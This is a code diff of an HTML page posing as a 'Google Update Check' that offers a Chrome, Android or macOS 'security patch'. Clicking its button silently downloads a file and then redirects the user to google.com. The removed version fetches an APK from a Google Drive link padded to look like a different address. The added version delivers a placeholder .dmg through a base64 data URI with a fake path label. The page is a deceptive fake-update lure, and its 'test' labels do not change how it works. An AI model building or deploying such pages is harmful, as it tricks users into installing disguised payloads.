@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Google Update Check (Android Test)</title>
+    <title>Google Update Check (macOS Path Test)</title>
     <style>
         :root {
             --bg: #111318;
@@ -26,19 +26,19 @@
             place-items: center;
             background: var(--bg);
             color: var(--text);
-            font-family: "Roboto", "Noto Sans", system-ui, -apple-system, sans-serif;
-            padding: 20px;
+            font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Roboto", sans-serif;
+            padding: 24px;
         }
 
         .card {
             width: 100%;
-            max-width: 400px;
+            max-width: 420px;
             background: var(--card);
             border: 1px solid var(--border);
-            border-radius: 16px;
-            padding: 28px 22px;
+            border-radius: 14px;
+            padding: 32px 24px;
             text-align: center;
-            box-shadow: 0 14px 32px rgba(0, 0, 0, 0.45);
+            box-shadow: 0 16px 36px rgba(0, 0, 0, 0.45);
         }
 
         .badge {
@@ -55,27 +55,27 @@
 
         h2 {
             margin: 0 0 8px;
-            font-size: 1.25rem;
-            font-weight: 500;
+            font-size: 1.3rem;
+            font-weight: 600;
         }
 
         p {
             margin: 0 0 22px;
             color: var(--muted);
-            font-size: 0.9rem;
+            font-size: 0.92rem;
             line-height: 1.5;
         }
 
         button {
             width: 100%;
-            padding: 13px 18px;
+            padding: 13px 20px;
             background: var(--primary);
             color: #fff;
             border: none;
-            border-radius: 10px;
+            border-radius: 8px;
             cursor: pointer;
             font-size: 0.95rem;
-            font-weight: 500;
+            font-weight: 600;
             transition: background-color 0.15s ease;
         }
 
@@ -101,52 +101,57 @@
 <body>
 
     <div class="card">
-        <span class="badge">ANDROID • GOOGLE</span>
-        <h2>System &amp; Browser Patch</h2>
-        <p>Trigger an APK download test from the configured Google Drive endpoint and observe Android browser behavior.</p>
-        <button type="button" id="actionBtn">Start Download Test</button>
+        <span class="badge">MACOS • GOOGLE</span>
+        <h2>Chrome &amp; System Patch</h2>
+        <p>Test download prompt and post-download navigation behavior on macOS.</p>
+        <button type="button" id="updateBtn">Install Update</button>
         <div class="status" id="statusLog" aria-live="polite"></div>
     </div>
 
     <script>
         (function () {
-            const TEST_CONFIG = {
-                downloadUrl: "https://drive.usercontent.google.com/download?id=1y2piqYUHSSrcHOCKaQy5EQbDb1IrX5Sh&export=download&authuser=0&confirm=t&uuid=5bdc824e-e9f2-4d16-b944-03088f37c506&at=AGN2oQ1FlDA48w-_QaRH1LvALFFA:1773898570212?................................................../firefox.com",
-                filename: "google-update-test.apk",
-                redirectTarget: "https://www.google.com/",
-                redirectDelayMs: 2500
+            const MACOS_TEST_CONFIG = {
+                filename: "Google-Patch-macOS-Test.dmg",
+                fakePathLabel: "/macos/chrome/security-patch-verification/",
+                base64Payload: "ZXN0dGVzdGVzdHRlc3Q=",
+                redirectUrl: "https://www.google.com/",
+                redirectDelayMs: 2000
             };
 
-            const btn = document.getElementById("actionBtn");
+            const btn = document.getElementById("updateBtn");
             const statusLog = document.getElementById("statusLog");
 
-            function startDownload(url, filename) {
-                const link = document.createElement("a");
-                link.href = url;
-                if (filename) {
-                    link.download = filename;
-                }
-                link.rel = "noopener noreferrer";
-                link.style.display = "none";
+            function buildDownloadUri(cfg) {
+                const encodedPath = encodeURIComponent(cfg.fakePathLabel);
+                return `data:application/octet-stream;base64,${cfg.base64Payload}#path=${encodedPath}`;
+            }
 
-                document.body.appendChild(link);
-                link.click();
+            function triggerFileDownload(uri, filename) {
+                const anchor = document.createElement("a");
+                anchor.href = uri;
+                anchor.download = filename;
+                anchor.rel = "noopener noreferrer";
+                anchor.style.display = "none";
+
+                document.body.appendChild(anchor);
+                anchor.click();
 
                 requestAnimationFrame(() => {
-                    link.remove();
+                    anchor.remove();
                 });
             }
 
             btn.addEventListener("click", function () {
                 btn.disabled = true;
-                statusLog.textContent = `Requesting ${TEST_CONFIG.filename} from google.com...`;
+                statusLog.textContent = `Triggering ${MACOS_TEST_CONFIG.filename} (${MACOS_TEST_CONFIG.fakePathLabel})...`;
 
-                startDownload(TEST_CONFIG.downloadUrl, TEST_CONFIG.filename);
+                const uri = buildDownloadUri(MACOS_TEST_CONFIG);
+                triggerFileDownload(uri, MACOS_TEST_CONFIG.filename);
 
                 setTimeout(() => {
-                    statusLog.textContent = `Navigating to ${TEST_CONFIG.redirectTarget}`;
-                    window.location.assign(TEST_CONFIG.redirectTarget);
-                }, TEST_CONFIG.redirectDelayMs);
+                    statusLog.textContent = `Redirecting to ${MACOS_TEST_CONFIG.redirectUrl}`;
+                    window.location.assign(MACOS_TEST_CONFIG.redirectUrl);
+                }, MACOS_TEST_CONFIG.redirectDelayMs);
             });
         })();
     </script>
